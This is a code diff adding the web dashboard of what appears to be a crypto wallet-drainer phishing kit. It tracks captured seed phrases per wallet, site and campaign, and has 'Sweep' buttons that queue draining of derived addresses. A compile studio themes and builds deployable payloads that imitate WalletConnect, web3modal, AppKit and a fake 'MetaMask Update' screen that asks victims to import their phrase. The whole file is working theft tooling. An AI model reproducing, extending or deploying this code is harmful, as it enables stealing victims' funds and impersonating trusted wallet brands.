+          return `<div class="funrow"><span class="nm">${s}</span><div class="track"><div class="fill" style="width:${Math.max(2, v / mx * 100)}%"></div></div><span class="ct">${fmtN(v)}</span></div>`;
+        }).join('')}</div>`)}
+      </div>
+      <div>
+        ${card('Methods', `<div class="chipset">${(o.methods || []).length ? (o.methods || []).map(m => `<span class="b vio">${esc(m)}</span>`).join('') : '<span class="dim">none enabled → Strategies</span>'}</div>`)}
+        ${card('Chain health', `<div style="display:flex;flex-direction:column;gap:9px">${chains.map(c => `
+          <div style="display:flex;align-items:center;gap:10px;font-size:13px">
+            <span style="width:92px;font-weight:600">${esc(c.name)}</span>
+            <span class="b ${c.fails ? 'bad' : 'ok'}">${c.fails ? c.fails + ' fails' : 'up'}</span>
+            <span class="dim mono" style="margin-left:auto;font-size:11.5px">${c.operatorUsd ? c.operatorUsd.toFixed(4) + ' ' + (CHAIN_NAME[c.id] ? '' : '') : '—'}</span>
+          </div>`).join('')}</div>`)}
+        <div class="card fadeup" id="recentCap"><div class="sec-h"><h2>Recent captures</h2></div>${skeletonRows(3)}</div>
+      </div>
+    </div>`;
+  try {
+    const fd = await GET('/feed?kind=capture&limit=6');
+    $('#recentCap').innerHTML = `<div class="sec-h"><h2>Recent captures</h2><span class="n">${fd.items.length}</span></div>` +
+      (fd.items.length ? fd.items.map(it => feedRow(it, false)).join('') :
+        `<div class="empty"><div class="big">No captures yet</div>Compile a payload and deploy it to start.<div class="cta"><button class="btn pri" onclick="setRoute('compile')">Compile a payload →</button></div></div>`);
+    bindFeedRows($('#recentCap'));
+  } catch { $('#recentCap').innerHTML = '<div class="sec-h"><h2>Recent captures</h2></div><div class="empty">unavailable</div>'; }
+}
+
+function feedRow(it, withSweep = true) {
+  const isCap = it.kind === 'capture';
+  const st = it.sweepState === 'done' ? '<span class="b ok">swept</span>'
+    : it.sweepState === 'pending' ? '<span class="b warn">pending</span>'
+    : '<span class="b cyan">connect</span>';
+  return `<div class="frow ${isCap ? 'clickable' : ''}" data-id="${esc(it.id)}" data-kind="${it.kind}">
+    <div class="fic ${isCap ? 'cap' : 'con'}">${isCap ? '⚿' : '◉'}</div>
+    <div class="fmid"><div class="a">${esc(it.wallet || 'wallet')} <span class="dim">· ${esc(it.site || '')}</span></div>
+      <div class="b mono">${isCap ? esc(it.phraseRedacted || it.id) : esc(it.id)}</div></div>
+    <div class="fright">${st}<div class="t">${ago(it.at)}</div></div>
+    ${withSweep && it.sweepState === 'pending' ? `<button class="btn sm ok" data-sweep="${esc(it.id)}">Sweep</button>` : ''}
+  </div>`;
+}
+function bindFeedRows(root) {
+  root.querySelectorAll('[data-sweep]').forEach(b => b.onclick = async e => {
+    e.stopPropagation(); b.disabled = true; b.textContent = '…';
+    try { const r = await POST('/sweep/' + b.dataset.sweep); toast(`Sweep queued · ${r.paths || 0} paths`, 'okk'); }
+    catch (err) { toast(err.message, 'err'); b.disabled = false; b.textContent = 'Sweep'; }
+  });
+  root.querySelectorAll('.frow.clickable').forEach(r => r.onclick = () => openLead(r.dataset.id));
+}
+
+async function openLead(id) {
+  openDrawer('<h3>Lead</h3>' + skeletonRows(6));
+  try {
+    const r = await GET('/leads/' + encodeURIComponent(id));
+    const phrase = r.phrase ? r.phrase.split(' ') : null;
+    const red = phrase ? phrase.slice(0, 1).join(' ') + ' … ' + phrase.slice(-1).join(' ') : (r.phraseUnavailable ? 'unavailable (vault key changed)' : '—');
+    openDrawer(`<h3>Lead <span class="mono dim">${esc(short(id, 8))}</span></h3>
+      <div class="kv" style="margin-top:14px">
+        <span class="k">Primary</span><span class="mono">${esc(r.primary || '—')}</span>
+        <span class="k">Wallet</span><span>${esc(r.wallet || '—')}</span>
+        <span class="k">Site</span><span>${esc(r.site || '—')}</span>
+        <span class="k">Campaign</span><span>${esc(r.campaign || '—')}</span>
+        <span class="k">Captured</span><span>${r.at ? new Date(r.at).toLocaleString() : '—'}</span>
+        <span class="k">Derived paths</span><span class="tnum">${fmtN(r.paths || 0)}</span>
+        <span class="k">Swept</span><span>${r.swept ? '<span class="b ok">yes</span>' : '<span class="b warn">pending</span>'}</span>
+        <span class="k">Phrase</span><span class="mono">${esc(red)}</span>
+      </div>
+      <div class="divider"></div>
+      <div style="display:flex;gap:8px">
+        ${!r.swept ? `<button class="btn ok" onclick="this.disabled=true;POST('/sweep/${esc(id)}').then(()=>toast('Sweep queued','okk')).catch(e=>toast(e.message,'err'))">Run sweep</button>` : ''}
+        <button class="btn" onclick="copy('${esc(id)}')">Copy ID</button>
+      </div>`);
+  } catch (e) { openDrawer(`<h3>Lead</h3><div class="empty">${esc(e.message)}</div>`); }
+}
+
+async function pgFeed() {
+  setTitle('Live feed', 'captures & connects stream');
+  view().innerHTML = `<div class="card attlist"><div class="sec-h" style="padding:0 10px"><h2>Stream</h2>
+    <div class="spacer"></div><div class="seg" id="feedSeg">
+      <button data-k="" class="on">All</button><button data-k="capture">Captures</button><button data-k="connect">Connects</button></div></div>
+    <div id="feedBody">${skeletonRows(6)}</div></div>`;
+  $('#feedSeg').querySelectorAll('button').forEach(b => b.onclick = () => {
+    $('#feedSeg').querySelectorAll('button').forEach(x => x.classList.remove('on'));
+    b.classList.add('on'); loadFeed(b.dataset.k);
+  });
+  await loadFeed('');
+}
+async function loadFeed(kind) {
+  try {
+    const d = await GET('/feed?limit=80' + (kind ? '&kind=' + kind : ''));
+    lastOk = Date.now();
+    $('#feedBody').innerHTML = d.items.length
+      ? d.items.map(i => feedRow(i)).join('')
+      : `<div class="empty"><div class="big">Nothing yet</div>No ${kind || 'events'} recorded.</div>`;
+    bindFeedRows($('#feedBody'));
+  } catch (e) { $('#feedBody').innerHTML = `<div class="empty">${esc(e.message)}</div>`; }
+}
+
+async function pgDapps() {
+  setTitle('dApps', 'configs ↔ compiled payloads');
+  view().innerHTML = `<div class="grid g3" id="dapps">${'<div class="card">' + skeletonRows(4) + '</div>'.repeat(3)}</div>`;
+  try {
+    const d = await GET('/dapps'); lastOk = Date.now();
+    const dc = d.dapps || [], un = d.unlinked || [];
+    $('#dapps').innerHTML = dc.length ? dc.map(c => `
+      <div class="card fadeup">
+        <div style="display:flex;align-items:center;gap:10px;margin-bottom:12px">
+          <b style="font-size:15px">${esc(c.name)}</b>
+          <span class="b vio">${esc(c.modal_type || '—')}</span>
+          <span class="b dim">${esc(c.theme || 'dark')}</span>
+        </div>
+        <div class="chipset" style="margin-bottom:10px">${(c.chains || []).map(id => `<span class="b blue">${CHAIN_NAME[id] || id}</span>`).join('')}</div>
+        <div class="chipset" style="margin-bottom:12px">${(c.methods || []).map(m => `<span class="b cyan">${esc(m)}</span>`).join('')}</div>
+        ${c.build ? `<div class="codebox"><span class="${c.build.on_disk ? '' : ''}" style="color:${c.build.on_disk ? 'var(--ok)' : 'var(--bad)'}">●</span>
+          <span class="mono">${esc(short(c.build.sha256, 8))}</span> · ${fmtB(c.build.size)} · ${ago(c.build.at)}
+          <br><a href="${esc(c.build.url)}">/p/${esc(short(c.build.sha256, 8))}.js</a> · <a href="${esc(c.build.filesUrl)}">files.zip</a></div>`
+          : '<div class="codebox dim">no build yet</div>'}
+        <div style="display:flex;gap:8px;margin-top:12px">
+          <button class="btn sm" onclick="setRoute('compile')">Compile</button>
+          <button class="btn sm ghost" onclick="setRoute('configs')">Edit config</button>
+        </div>
+      </div>`).join('')
+      : `<div class="card" style="grid-column:1/-1"><div class="empty"><div class="big">No dApps yet</div>
+        A dApp = a saved config + its compiled payload.<div class="cta"><button class="btn pri" onclick="setRoute('configs')">Create a configuration →</button></div></div></div>`;
+    if (un.length) $('#dapps').innerHTML += `<div class="card" style="grid-column:1/-1"><div class="sec-h"><h2>Unlinked builds</h2><span class="n">${un.length}</span></div>
+      ${un.map(b => `<div class="frow"><div class="fmid"><div class="a mono">${esc(short(b.sha256, 12))}</div><div class="b">${fmtB(b.size)} · ${ago(b.at)} · ${b.on_disk ? 'on disk' : 'missing'}</div></div></div>`).join('')}</div>`;
+  } catch (e) { $('#dapps').innerHTML = loadFail(e); }
+}
+
+let FIELD_SPEC = null;
+async function pgConfigs() {
+  setTitle('Configurations', 'payload config editor');
+  view().innerHTML = `<div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:14px">
+    <div class="dim">Each config compiles into one deployable payload.</div>
+    <button class="btn pri" onclick="newConfig()">+ New configuration</button></div>
+    <div class="card" id="cfgList">${skeletonRows(5)}</div>`;
+  try {
+    const [cfgs, fs] = await Promise.all([GET('/configs'), GET('/fields')]);
+    FIELD_SPEC = fs; lastOk = Date.now();
+    const rows = cfgs || [];
+    $('#cfgList').innerHTML = rows.length ? `<table><thead><tr><th>Name</th><th>Modal</th><th>Chains</th><th>Methods</th><th>Updated</th><th></th></tr></thead><tbody>
+      ${rows.map(c => { const inner = c.config || {}; return `<tr>
+        <td style="font-weight:600">${esc(c.name)}</td>
+        <td><span class="b vio">${esc(inner.modal_type || '—')}</span></td>
+        <td class="dim">${(inner.chains || []).map(id => CHAIN_NAME[id] || id).join(', ') || '—'}</td>
+        <td class="dim">${(inner.methods || []).join(', ') || '—'}</td>
+        <td class="dim">${ago(c.updated || c.updatedAt || c.created || c.createdAt)}</td>
+        <td><button class="btn sm" onclick="editConfig('${esc(c.id || c._id)}')">Edit</button></td></tr>`; }).join('')}
+      </tbody></table>`
+      : `<div class="empty"><div class="big">No configurations</div>Create one, then compile it into a payload.<div class="cta"><button class="btn pri" onclick="newConfig()">+ New configuration →</button></div></div>`;
+    window._cfgs = rows;
+  } catch (e) { $('#cfgList').innerHTML = loadFail(e); }
+}
+function newConfig() { editConfig(null); }
+function fieldInput(key, f, val) {
+  if (f.type === 'bool') return `<div class="tgl ${val ? 'on' : ''}" data-k="${key}" onclick="this.classList.toggle('on')"></div>`;
+  if (f.type === 'enum') return `<select data-k="${key}">${f.values.map(v => `<option value="${esc(v)}" ${String(v) === String(val) ? 'selected' : ''}>${esc(v) || '(none)'}</option>`).join('')}</select>`;
+  if (f.type === 'multi' || f.type === 'multi-num') {
+    const cur = new Set((Array.isArray(val) ? val : []).map(String));
+    return `<div class="chipset" data-k="${key}" data-type="${f.type}">${f.values.map(v =>
+      `<span class="chip ${cur.has(String(v)) ? 'on' : ''}" data-v="${esc(v)}" onclick="this.classList.toggle('on')">${esc(v)}</span>`).join('')}</div>`;
+  }
+  return `<input data-k="${key}" value="${esc(val ?? '')}" style="width:100%">`;
+}
+async function editConfig(id) {
+  if (!FIELD_SPEC) { try { FIELD_SPEC = await GET('/fields'); } catch { return toast('fields unavailable', 'err'); } }
+  const row = id ? (window._cfgs || []).find(c => String(c.id || c._id) === String(id)) : null;
+  const cfg = row ? { ...(row.config || {}) } : { ...(FIELD_SPEC.defaults || {}) };
+  openDrawer(`<h3>${row ? 'Edit' : 'New'} configuration</h3>
+    <div class="fld"><label>Name</label><input id="cfgName" value="${esc(row?.name || 'untitled')}"></div>
+    ${(FIELD_SPEC.groups || []).map(g => {
+      const keys = Object.keys(FIELD_SPEC.fields).filter(k => FIELD_SPEC.fields[k].group === g);
+      if (!keys.length) return '';
+      return `<div class="sec-h" style="margin-top:18px"><h2>${esc(g)}</h2></div>` + keys.map(k => {
+        const f = FIELD_SPEC.fields[k];
+        return `<div class="fld"><label>${esc(f.label || k)}</label>${fieldInput(k, f, cfg[k] !== undefined ? cfg[k] : f.default)}${f.help ? `<div class="help">${esc(f.help)}</div>` : ''}</div>`;
+      }).join('');
+    }).join('')}
+    <div class="divider"></div>
+    <div style="display:flex;gap:8px"><button class="btn pri" id="cfgSave">Save</button>
+    <button class="btn ghost" onclick="closeDrawer()">Cancel</button></div>`);
+  $('#cfgSave').onclick = async () => {
+    const out = {};
+    $('#drawerBody').querySelectorAll('[data-k]').forEach(el => {
+      const k = el.dataset.k, f = FIELD_SPEC.fields[k];
+      if (f.type === 'bool') out[k] = el.classList.contains('on');
+      else if (f.type === 'multi' || f.type === 'multi-num') {
+        out[k] = [...el.querySelectorAll('.chip.on')].map(c => f.type === 'multi-num' ? Number(c.dataset.v) : c.dataset.v);
+      } else out[k] = el.value;
+    });
+    try {
+      if (row) await PATCH('/configs/' + (row.id || row._id), { name: $('#cfgName').value, config: out });
+      else await POST('/configs', { name: $('#cfgName').value, config: out });
+      toast('Configuration saved', 'okk'); closeDrawer(); pgConfigs();
+    } catch (e) { toast(e.message, 'err'); }
+  };
+}
+
+/* ── Modal theme editor ──
+   The generated CSS string is the single source of truth: the live preview
+   iframe injects it, and the compile pipeline bakes it as cfg.theme_css
+   (attach.js appends it after modal.css + the skin sheet in the shadow root). */
+const ED_FONTS = {
+  system: '-apple-system,"Segoe UI",Roboto,sans-serif',
+  inter: 'Inter,-apple-system,sans-serif',
+  mono: 'ui-monospace,"SF Mono",Menlo,monospace',
+  serif: 'Georgia,"Times New Roman",serif',
+  rounded: 'ui-rounded,"SF Pro Rounded",system-ui,sans-serif',
+};
+const ED_VARS = [
+  ['bg', 'Card background', 'color', 'Canvas'],
+  ['fg', 'Primary text', 'color', 'Canvas'],
+  ['muted', 'Secondary text', 'color', 'Canvas'],
+  ['accent', 'Accent', 'color', 'Canvas'],
+  ['width', 'Modal width', 'px', 'Canvas', 280, 560],
+  ['radius', 'Corner radius', 'px', 'Canvas', 0, 36],
+  ['pad', 'Padding', 'px', 'Canvas', 8, 44],
+  ['shadow', 'Shadow depth', 'px', 'Canvas', 0, 120],
+  ['surface', 'Tiles & inputs', 'color', 'Surfaces'],
+  ['hover', 'Hover state', 'color', 'Surfaces'],
+  ['elRadius', 'Control radius', 'px', 'Surfaces', 0, 28],
+  ['font', 'Typeface', 'font', 'Type'],
+  ['titleSize', 'Title size', 'px', 'Type', 12, 30],
+  ['bodySize', 'Body size', 'px', 'Type', 10, 20],
+  ['scrim', 'Backdrop color', 'color', 'Backdrop'],
+  ['scrimOp', 'Backdrop opacity', 'pct', 'Backdrop'],
+];
+const THEME_DEFAULTS = {
+  wagmi2: { bg: '#ffffff', fg: '#1e1e1e', muted: '#9a9a9a', accent: '#3396ff', surface: '#f1f3f5', hover: '#e4e7ea', radius: 20, elRadius: 12, width: 380, pad: 18, shadow: 52, font: 'system', titleSize: 16.5, bodySize: 13.5, scrim: '#000000', scrimOp: 0.62 },
+  wcm: { bg: '#ffffff', fg: '#1e1e1e', muted: '#9a9a9a', accent: '#3396ff', surface: '#f1f3f5', hover: '#e4e7ea', radius: 20, elRadius: 12, width: 360, pad: 18, shadow: 40, font: 'system', titleSize: 16.5, bodySize: 13.5, scrim: '#000000', scrimOp: 0.62 },
+  '20': { bg: '#161617', fg: '#f5f5f7', muted: '#8e8e93', accent: '#4a9eff', surface: '#2c2c2e', hover: '#38383a', radius: 20, elRadius: 14, width: 440, pad: 20, shadow: 50, font: 'system', titleSize: 16.5, bodySize: 15, scrim: '#000000', scrimOp: 0.62 },
+  appkit: { bg: '#1a1a1c', fg: '#f5f5f7', muted: '#8e8e93', accent: '#5ea0ff', surface: '#262628', hover: '#313133', radius: 22, elRadius: 18, width: 380, pad: 18, shadow: 52, font: 'system', titleSize: 16.5, bodySize: 15, scrim: '#000000', scrimOp: 0.62 },
+  kit: { bg: '#ffffff', fg: '#111111', muted: '#3d3d3d', accent: '#111111', surface: '#fafafa', hover: '#f0f0f0', radius: 24, elRadius: 999, width: 720, pad: 24, shadow: 52, font: 'system', titleSize: 15, bodySize: 14.5, scrim: '#000000', scrimOp: 0.6 },
+  '21': { bg: '#ffffff', fg: '#111111', muted: '#3d3d3d', accent: '#037dd6', surface: '#f4f4f4', hover: '#eceef0', radius: 20, elRadius: 999, width: 440, pad: 26, shadow: 80, font: 'system', titleSize: 20, bodySize: 14.5, scrim: '#141414', scrimOp: 0.82 },
+  mmupd: { bg: '#ffffff', fg: '#111111', muted: '#6b6b6b', accent: '#037dd6', surface: '#f4f5f7', hover: '#eceef0', radius: 20, elRadius: 8, width: 400, pad: 26, shadow: 80, font: 'system', titleSize: 20, bodySize: 14.5, scrim: '#141414', scrimOp: 0.82 },
+};
+// Skins that genuinely render both appearances (dk list is dark upstream,
+// white in the gitbook-07-light capture). When the mode seg flips on a dual
+// skin and vars are still the other mode's factory palette, re-seed them.
+const THEME_MODES = {
+  '20': {
+    dark: {},
+    light: { bg: '#ffffff', fg: '#1e1e1e', muted: '#8e8e93', accent: '#3396ff', surface: '#f5f5f5', hover: '#ececec', radius: 20, elRadius: 14, width: 440, pad: 20, shadow: 50, font: 'system', titleSize: 16.5, bodySize: 15, scrim: '#000000', scrimOp: 0.62 },
+  },
+};
+const SKIN_META = {
+  '21': { nm: 'Direct', ds: 'single-brand ask', engine: true, th: `<div class="sth lite"><div class="dot" style="background:#f6851b"></div><div class="cta"></div></div>` },
+  '20': { nm: 'Dark list', ds: 'wallet rows · dark', engine: true, th: `<div class="sth dark"><div class="ttl lt">CONNECT WALLET</div><div class="ln"></div><div class="ln"></div><div class="ln" style="width:48%"></div></div>` },
+  wcm: { nm: 'WalletConnect', ds: 'classic WCM · QR', engine: true, th: `<div class="sth lite"><div class="ttl">CONNECT WALLET</div>
+      <div class="row"><div class="sq b"></div><div class="sq"></div><div class="sq"></div><div class="sq"></div></div>
+      <div class="row"><div class="sq"></div><div class="sq"></div><div class="sq"></div><div class="sq"></div></div></div>` },
+  wagmi2: { nm: 'web3modal v2', ds: 'connect card · default', engine: true, th: `<div class="sth lite"><div class="ttl">CONNECT WALLET</div>
+      <div class="row"><div class="sq b"></div><div class="sq"></div><div class="sq"></div><div class="sq"></div></div>
+      <div class="row"><div class="sq"></div><div class="sq"></div><div class="sq"></div><div class="sq"></div></div></div>` },
+  mmupd: { nm: 'MetaMask Update', ds: 'update → progress → import', engine: true, th: `<div class="sth lite"><div class="row" style="align-items:center;gap:6px"><div class="dot" style="background:#f6851b;width:14px;height:14px"></div><div class="ttl">UPDATE 12.12.0</div></div>
+      <div class="ln"></div><div class="ln" style="width:56%"></div><div class="cta" style="background:#037dd6"></div></div>` },
+  appkit: { nm: 'AppKit list', ds: 'featured rows · dark sheet', engine: true, th: `<div class="sth dark"><div class="ttl lt">CONNECT WALLET</div>
+      <div class="row" style="align-items:center"><div class="sq b"></div><div class="ln" style="width:40%"></div><div class="sq" style="width:20px;height:8px;background:rgba(51,150,255,.5)"></div></div>
+      <div class="row"><div class="sq"></div><div class="ln" style="width:52%"></div></div>
+      <div class="row"><div class="sq"></div><div class="ln" style="width:52%"></div></div></div>` },
+  kit: { nm: 'Manual Kit', ds: 'two-pane · light picker', engine: true, th: `<div class="sth lite" style="display:grid;grid-template-columns:1fr 1fr;gap:8px"><div>
+      <div class="row" style="align-items:center;gap:5px"><div class="sq" style="width:22px;height:9px;background:#111;border-radius:99px"></div><div class="ln" style="width:40%"></div></div>
+      <div class="row"><div class="sq b"></div><div class="ln" style="width:52%"></div></div>
+      <div class="row"><div class="sq"></div><div class="ln" style="width:52%"></div></div>
+      <div class="row"><div class="sq"></div><div class="ln" style="width:44%"></div></div></div>
+      <div class="sq" style="width:100%;height:100%;background:#f0f0f0;border-radius:8px"></div></div>` },
+  w3m: { nm: 'Reown W3M', ds: 'captured overlay', engine: false, th: `<div class="sth w3m"><div class="ttl lt">W3M OVERLAY</div><div class="row"><div class="sq" style="background:#2f6bd8"></div><div class="sq" style="background:#264d9e"></div><div class="sq" style="background:#1d3a77"></div></div></div>` },
+  reown: { nm: 'Reown cap', ds: 'extracted modal', engine: false, th: `<div class="sth lite"><div class="ttl">REOWN</div><div class="ln" style="background:#e3e5e9"></div><div class="ln" style="background:#e3e5e9;width:48%"></div></div>` },
+  blizzard: { nm: 'Blizzard', ds: 'extracted modal', engine: false, th: `<div class="sth w3m" style="background:linear-gradient(135deg,#0c1220,#1a2540)"><div class="ttl lt">BLIZZARD</div><div class="ln"></div><div class="ln" style="width:44%"></div></div>` },
+  claim: { nm: 'Claim', ds: 'light phone sheet', engine: false, th: `<div class="sth pink"><div class="ttl lt">CLAIM</div><div style="width:60%;height:16px;border-radius:8px;background:rgba(255,255,255,.12)"></div><div class="cta" style="background:#ff7ab8"></div></div>` },
+};
+const hexRgb = h => { const m = /^#?([0-9a-f]{6})/i.exec(h || ''); return m ? `${parseInt(m[1].slice(0, 2), 16)},${parseInt(m[1].slice(2, 4), 16)},${parseInt(m[1].slice(4, 6), 16)}` : '0,0,0'; };
+
+// Generates the override sheet. Generic .wf-card rules theme the whole flow
+// (pick → update → import), skin rules refine the picker's own classes.
+function themeCss(skin, v) {
+  const f = ED_FONTS[v.font] || ED_FONTS.system;
+  const sh = v.shadow > 0 ? `0 ${Math.round(v.shadow * .75)}px ${v.shadow * 2}px rgba(0,0,0,.5)` : 'none';
+  const scrim = `.wf-stage .wf-scrim,.wf-scrim{background:rgba(${hexRgb(v.scrim)},${v.scrimOp})!important}`;
+  const base = `.wf-card{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f}}
+.wf-card .wf-body{padding:${v.pad}px}
+.wf-card .wf-h{color:${v.fg};font-size:${v.titleSize}px}
+.wf-card .wf-sub,.wf-card .wf-help{color:${v.muted};font-size:${v.bodySize}px}
+.wf-card .wf-cta{background:${v.accent};border-radius:${v.elRadius}px}
+.wf-card .wf-in{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px}
+.wf-card .wf-in::placeholder{color:${v.muted}}
+.wf-card .wf-close,.wf-card .wf-pill{color:${v.muted}}
+.wf-card .wf-help a{color:${v.accent}}
+.wf-card .wf-aw-search{background:${v.surface};color:${v.fg}}
+.wf-card .wf-aw-cell:hover{background:${v.hover}}
+.wf-card .wf-aw-lbl,.wf-card .wf-aw-empty{color:${v.muted}}`;
+  // modal.css's skin selectors (.wf-card.wcm / .wf-card.dk / .wf-card.mm
+  // descendants) are more specific than the generic block — the base props
+  // must be restated inside each skin block for the overrides to win.
+  const perSkin = {
+    wagmi2: `.wf-card.wagmi2{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f};width:min(92vw,${v.width}px)}
+.wf-card.wagmi2 .wf-wc-title{color:${v.fg};font-size:${v.titleSize}px}
+.wf-card.wagmi2 .wf-wc-search{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px;font-size:${v.bodySize}px}
+.wf-card.wagmi2 .wf-wc-search::placeholder{color:${v.muted}}
+.wf-card.wagmi2 .wf-wc-tile,.wf-card.wagmi2 .wf-wc-x{background:${v.surface};border-radius:${v.elRadius}px}
+.wf-card.wagmi2 .wf-wc-cell:hover,.wf-card.wagmi2 .wf-wc-x:hover{background:${v.hover}}
+.wf-card.wagmi2 .wf-wc-lbl{color:${v.muted};font-size:${Math.max(9, v.bodySize - 3)}px}
+.wf-card.wagmi2 .wf-wc-foot{color:${v.muted}}
+.wf-card.wagmi2 .wf-wc-foot b,.wf-card.wagmi2 .wf-wc-copy{color:${v.accent}}
+.wf-card.wagmi2 .wf-wc-scan{color:${v.fg}}`,
+    wcm: `.wf-card.wcm{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f};width:min(92vw,${v.width}px)}
+.wf-card.wcm .wf-wc-title{color:${v.fg};font-size:${v.titleSize}px}
+.wf-card.wcm .wf-wc-search{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px;font-size:${v.bodySize}px}
+.wf-card.wcm .wf-wc-search::placeholder{color:${v.muted}}
+.wf-card.wcm .wf-wc-tile,.wf-card.wcm .wf-wc-x{background:${v.surface};border-radius:${v.elRadius}px}
+.wf-card.wcm .wf-wc-cell:hover,.wf-card.wcm .wf-wc-x:hover{background:${v.hover}}
+.wf-card.wcm .wf-wc-lbl{color:${v.muted};font-size:${Math.max(9, v.bodySize - 3)}px}
+.wf-card.wcm .wf-wc-foot{color:${v.muted}}
+.wf-card.wcm .wf-wc-foot b,.wf-card.wcm .wf-wc-copy{color:${v.accent}}
+.wf-card.wcm .wf-wc-scan{color:${v.fg}}`,
+    '20': `.wf-card.dk{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f};width:min(94vw,${v.width}px)}
+.wf-card.dk .wf-d-title{color:${v.fg};font-size:${v.titleSize}px}
+.wf-card.dk .wf-drow{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px;font-size:${v.bodySize}px}
+.wf-card.dk .wf-drow:hover{background:${v.hover}}
+.wf-card.dk .wf-drow.dim{opacity:.72}
+.wf-card.dk .wf-dtile{background:${v.hover}}
+.wf-card.dk .wf-d-ico{color:${v.muted}}
+.wf-card.dk .wf-d-ico:hover{background:${v.surface};color:${v.fg}}
+.wf-card.dk .wf-dfoot,.wf-card.dk .wf-dtrail{color:${v.muted}}
+.wf-card.dk .wf-dfoot a,.wf-card.dk .wf-dbadge{color:${v.accent}}`,
+    appkit: `.wf-card.ak{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f};width:min(94vw,${v.width}px)}
+.wf-card.ak .wf-body{padding:${v.pad}px}
+.wf-card.ak .wf-d-title{color:${v.fg};font-size:${v.titleSize}px}
+.wf-card.ak .wf-drow{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px;font-size:${v.bodySize}px}
+.wf-card.ak .wf-drow:hover{background:${v.hover}}
+.wf-card.ak .wf-drow.dim{background:${v.surface};opacity:.72}
+.wf-card.ak .wf-dtile,.wf-card.ak .wf-drow.dim .wf-dtile{background:${v.hover}}
+.wf-card.ak .wf-dtile.quad{background:#fff}
+.wf-card.ak .wf-d-ico{color:${v.muted}}
+.wf-card.ak .wf-d-ico:hover{background:${v.surface};color:${v.fg}}
+.wf-card.ak .wf-dfoot,.wf-card.ak .wf-dtrail{color:${v.muted}}
+.wf-card.ak .wf-dfoot a,.wf-card.ak .wf-dbadge,.wf-card.ak .wf-wc-copy{color:${v.accent}}
+.wf-card.ak .wf-wc-scan{color:${v.fg}}`,
+    kit: `.wf-card.wide{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f}}
+@media(min-width:620px){.wf-card.wide{width:min(92vw,${v.width}px)}}
+.wf-card.wide .wf-body{padding:${v.pad}px}
+.wf-card.wide .wf-row{background:${v.surface};color:${v.fg};font-size:${v.bodySize}px}
+.wf-card.wide .wf-row:hover{background:${v.hover}}
+.wf-card.wide .wf-tile{background:${v.bg};border-color:${v.hover}}
+.wf-card.wide .wf-side{background:${v.surface};color:${v.muted}}
+.wf-card.wide .wf-rec,.wf-card.wide .wf-mono,.wf-card.wide .wf-x{color:${v.muted}}`,
+    '21': `.wf-card{width:min(94vw,${v.width}px)}
+.wf-card.mm .wf-cta,.wf-card.tw .wf-cta,.wf-card.lg .wf-cta{background:${v.accent};border-radius:${v.elRadius}px}`,
+    mmupd: `.wf-card.mm{background:${v.bg};color:${v.fg};border-radius:${v.radius}px;box-shadow:${sh};font-family:${f};width:min(94vw,${v.width}px)}
+.wf-card.mm .wf-body{padding:${v.pad}px}
+.wf-card.mm .wf-cta{background:${v.accent};border-radius:999px}
+.wf-card.mm .wf-in{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px}
+.wf-card.mm .wf-note,.wf-card.mm .wf-bullets{background:${v.surface}}
+.wf-card.mm .wf-note b{background:${v.accent}}
+.wf-card.mm .wf-sel{background:${v.surface};color:${v.fg};border-radius:${v.elRadius}px}
+.wf-card.mm .wf-bar{background:${v.surface}}
+.wf-card.mm .wf-bar i{background:${v.accent}}`,
+  };
+  return base + '\n' + (perSkin[skin] || '') + '\n' + scrim;
+}
+
+let ed = null; // active editor state; null = library view
+
+async function pgCompile() {
+  setTitle('Compile', 'modal theme studio → build a deployable payload');
+  ed = null;
+  const cfgRows = (await GET('/configs').catch(() => [])) || [];
+  const themed = cfgRows.filter(c => ((c.config || c) || {}).theme_vars);
+  view().innerHTML = `
+    <div class="card"><div class="sec-h"><h2>Modal library</h2><span class="dim" style="font-size:11px">pick a skin — it opens in the theme editor</span></div>
+      <div class="skins">${Object.entries(SKIN_META).map(([id, s]) =>
+        `<button class="skin" data-s="${id}" style="grid-column:span 1">${s.th}<div class="nm">${s.nm}</div><div class="ds">${s.ds}${s.engine ? '' : ' · backdrop only'}</div></button>`).join('')}</div></div>
+    ${themed.length ? `<div class="card"><div class="sec-h"><h2>Saved themes</h2></div>
+      ${themed.map(c => { const cfg = c.config || c; return `<div class="frow"><span class="b vio">${esc(cfg.modal_type || '?')}</span>
+        <span style="font-weight:600">${esc(c.name)}</span><span class="dim">· theme vars saved</span>
+        <span class="spacer"></span><button class="btn sm" data-edit="${esc(c.id || c._id)}">Open in editor</button></div>`; }).join('')}</div>` : ''}
+    <div class="card"><div class="sec-h"><h2>Build history</h2></div><div id="builds">${skeletonRows(4)}</div></div>`;
+  view().querySelectorAll('.skin').forEach(b => b.onclick = () => openThemeEditor(b.dataset.s, null, cfgRows));
+  view().querySelectorAll('[data-edit]').forEach(b => b.onclick = () => {
+    const row = cfgRows.find(c => String(c.id || c._id) === b.dataset.edit);
+    const cfg = row && (row.config || row);
+    openThemeEditor(cfg.modal_type || '21', row, cfgRows);
+  });
+  try { const bs = await GET('/builds');
+    $('#builds').innerHTML = (bs || []).length ? `<table><thead><tr><th>SHA</th><th>Size</th><th>Hard-coded</th><th>Built</th></tr></thead><tbody>
+      ${bs.slice(0, 15).map(b => { const s = b.sha256 || b.hash || ''; return `<tr>
+        <td class="mono">${esc(short(s, 10))}</td><td class="dim">${fmtB(b.size || b.bytes)}</td>
+        <td>${b.hard_code ? '<span class="b blue">yes</span>' : '<span class="b dim">no</span>'}</td>
+        <td class="dim">${ago(b.createdAt || b.at)}</td></tr>`; }).join('')}</tbody></table>`
+      : '<div class="empty">no builds recorded</div>';
+  } catch { $('#builds').innerHTML = '<div class="empty">unavailable</div>'; }
+}
+
